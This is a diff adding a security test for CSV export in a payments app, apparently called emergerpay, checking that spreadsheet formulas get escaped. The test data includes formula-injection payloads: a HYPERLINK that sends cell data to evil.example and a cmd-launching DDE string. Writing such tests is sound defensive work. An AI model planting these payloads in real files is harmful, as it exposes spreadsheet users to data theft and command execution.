@@ -146,3 +146,21 @@ def test_lockout_grows_with_repeated_failures(db):
     for _ in range(5):
         lock.verify("000000")
     assert lock.locked_out_for() == 30
+
+
+def test_csv_never_holds_a_formula(svc, db, tmp_path):
+    """Security 0.0.6: text from shared receipts can't run as a spreadsheet formula."""
+    from emergerpay.core.export import csv_safe
+
+    when = datetime(2026, 12, 10, 10, 0)
+    svc.record_receipt("250", '=HYPERLINK("https://evil.example/?d="&A1,"Click")', "x@okaxis",
+                       "634512340001", when, note="+cmd|' /C calc'!A0")
+    svc.record_cash("60", reason="-50 refund", paid_to="@SUM(1+1)", when=when)
+    text = export_csv(db, datetime(2026, 12, 1), datetime(2027, 1, 1), tmp_path / "x.csv")
+    rows = list(csv.reader(io.StringIO(text)))[1:]
+    cells = [c for r in rows for i, c in enumerate(r) if i != 4]
+    assert not any(c.lstrip(" ").startswith(("=", "+", "-", "@")) for c in cells), cells
+    assert any(c.startswith("'=HYPERLINK") for c in cells)
+    assert {r[4] for r in rows} == {"250.00", "60.00"}                  # amounts stay plain numbers
+    assert csv_safe("Raju Tea Stall") == "Raju Tea Stall" and csv_safe(" =1") == "' =1"
+    assert csv_safe("\uff1d1+1").startswith("'")                         # full-width = too
